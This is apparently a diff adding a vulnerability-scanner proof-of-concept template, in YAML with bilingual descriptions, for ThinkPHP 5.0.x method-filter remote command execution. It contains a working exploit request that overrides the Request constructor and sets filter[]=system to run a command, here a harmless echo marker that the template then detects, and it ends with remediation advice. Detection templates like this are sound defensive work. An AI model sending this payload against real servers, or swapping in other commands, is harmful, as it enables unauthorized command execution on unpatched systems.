@@ -1,0 +1,71 @@
+Id: null
+VulnIde: vuln-yh-thinkphp-5023-rce
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+- Method: POST
+  Url: /index.php?s=captcha
+  Headers: |
+    Content-Type: application/x-www-form-urlencoded
+  PostData: '_method=__construct&filter[]=system&method=get&get[]=echo TSS_TP5023_RCE_9X2Q77_OK'
+  Remark: thinkphp 5.0.x method filter 覆盖：_method=__construct 覆盖构造属性使 filter[]=system 作为数组回调执行，get[] 即命令参数（echo 唯一标记回显，无破坏性）
+MatchRules:
+- MatchType: text
+  ResponseIndex: 0
+  Target: body
+  Condition: contains
+  Content: TSS_TP5023_RCE_9X2Q77_OK
+  Logic: and
+  Remark: 命令执行结果回显的唯一标记串（页面不会自然出现，非路径回显）
+- MatchType: text
+  ResponseIndex: 0
+  Target: body
+  Condition: not_contains
+  Content: filter[] is not allowed
+  Logic: and
+  Remark: 排除 filter 参数被安全过滤拦截的响应（修复版/拦截器返回该提示时不判定）
+TestDepth: single-domain
+Verification: verified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+Fingerprint: ThinkPHP
+Lang: [php]
+Tech: [thinkphp]
+Tags: [rce, thinkphp]
+TagStatus: reviewed
+References: https://github.com/vulhub/vulhub/tree/master/thinkphp/5.0.23-rce
+PocType: yaml
+PocNum: 1
+Hash: ''
+Languages:
+  cn:
+    Name: ThinkPHP 5.0.x method filter 任意代码执行漏洞（5.0.23 及之前）
+    Description: |-
+      ThinkPHP 5.0.x（<= 5.0.23）框架在获取请求方法时允许通过 _method=__construct 覆盖 Request
+      类的构造属性，将 filter 属性覆盖为数组并注入 system 等函数，进而在 Request::input 处理
+      参数时以数组回调方式执行任意命令。
+      【判定依据】响应体出现命令执行回显的唯一标记串 TSS_TP5023_RCE_9X2Q77_OK
+      （echo 输出，非路径回显），且未出现 filter 参数被拦截的提示。
+      【已知欠债】目标禁用 system 函数或仅启用 passthru/exec 时本 payload 不回显，需换用
+      对应 filter 函数人工复测；不适用于非 PHP/非 ThinkPHP 站点（Lang/Tech 已标注）。
+    Solution: 升级 ThinkPHP 至 5.0.24+ / 5.1.31+；升级受限时可过滤 _method 参数并禁用 Request 类动态属性覆盖。
+    AffectedProducts: ThinkPHP 5.0.x <= 5.0.23
+  en:
+    Name: ThinkPHP 5.0.x method filter RCE (<= 5.0.23)
+    Description: |-
+      ThinkPHP 5.0.x (<= 5.0.23) allows overriding Request class properties via _method=__construct;
+      overwriting the filter property with an array injects system() and executes arbitrary commands
+      when Request::input processes parameters through array-based callbacks.
+      [Judgment basis] The response body contains the unique command-output marker
+      TSS_TP5023_RCE_9X2Q77_OK (echo output, not a path echo) and no filter-blocking notice.
+      [Known gap] Misses when system() is disabled (passthru/exec variants need manual retest);
+      PHP/ThinkPHP only (Lang/Tech tagged).
+    Solution: Upgrade ThinkPHP to 5.0.24+ / 5.1.31+; otherwise filter the _method parameter and disable dynamic property overriding on Request.
+    AffectedProducts: ThinkPHP 5.0.x <= 5.0.23
+DefaultLanguage: cn
+AddTime: 2026-11-21T21:20:00+08:00
